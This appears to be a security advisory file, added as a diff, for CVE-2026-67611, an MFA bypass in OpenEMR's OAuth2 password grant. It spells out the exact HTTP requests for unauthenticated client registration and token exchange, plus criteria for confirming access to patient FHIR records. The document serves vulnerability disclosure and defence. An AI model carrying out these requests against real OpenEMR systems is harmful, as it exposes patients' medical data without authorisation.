@@ -1,0 +1,82 @@
+# CVE-2026-67611 Advisory
+# OpenEMR OAuth2 Password Grant MFA Bypass
+
+## Source
+NVD API: https://services.nvd.nist.gov/rest/json/cves/2.0?cveId=CVE-2026-67611
+
+## References
+- https://jivasecurity.com/writeups/openemr-preauth-disclosure-password-grant
+- https://www.vulncheck.com/advisories/openemr-oauth2-password-grant-authentication-bypass-via-smart-configuration
+
+## Description
+OpenEMR through 8.2.0 has an authentication bypass. An attacker with valid 
+credentials can bypass multi-factor authentication (MFA). They register an 
+OAuth2 client through an unauthenticated dynamic registration endpoint, then 
+use the OAuth2 password grant to exchange their credentials for an API access 
+token. This skips the normal web login flow and any enforced MFA.
+
+## CVSS
+- CVSS v4.0: 8.6 HIGH (AV:N/AC:L/AT:N/PR:L/UI:N/VC:H/VI:H/VA:N/SC:N/SI:N/SA:N)
+- CVSS v3.1: 8.1 HIGH (AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N)
+
+## CWE
+CWE-308: Use of Single-factor Authentication
+
+## Affected Versions
+OpenEMR versions 0 through 8.2.0 (inclusive)
+
+## Technical Details
+
+### SMART on FHIR Configuration Discovery
+OpenEMR exposes OAuth2 configuration at:
+  GET /.well-known/smart-configuration
+
+This returns JSON with endpoints:
+- token_endpoint: /oauth2/{site}/token
+- registration_endpoint: /oauth2/{site}/registration
+
+### Dynamic Client Registration (Unauthenticated)
+  POST /oauth2/{site}/registration
+  Content-Type: application/json
+
+  Body fields:
+  - application_type: native
+  - redirect_uris: [http://localhost]
+  - client_name: test_client
+  - token_endpoint_auth_method: none
+  - grant_types: [password]
+  - scope: openid api:oemr api:fhir
+
+Response includes:
+- client_id: The registered client ID
+
+### OAuth2 Password Grant (Bypasses MFA)
+  POST /oauth2/{site}/token
+  Content-Type: application/x-www-form-urlencoded
+
+  Parameters:
+  - grant_type=password
+  - client_id={registered_client_id}
+  - username={valid_username}
+  - password={valid_password}
+  - scope=openid api:oemr api:fhir
+
+If credentials are valid, returns:
+- access_token: JWT token for API access
+- token_type: Bearer
+- expires_in: Token lifetime
+
+### Impact
+An attacker with valid credentials but blocked by MFA can:
+1. Register a new OAuth2 client without authentication
+2. Use password grant to get an access token directly
+3. Access protected API endpoints without completing MFA
+
+### Confirmation
+Successful exploitation is confirmed when:
+- access_token is present in the token response
+- token_type is Bearer
+- The token can be used to access /apis/{site}/fhir/Patient
+
+## Published: 2026-08-03
+## Last Modified: 2026-09-01
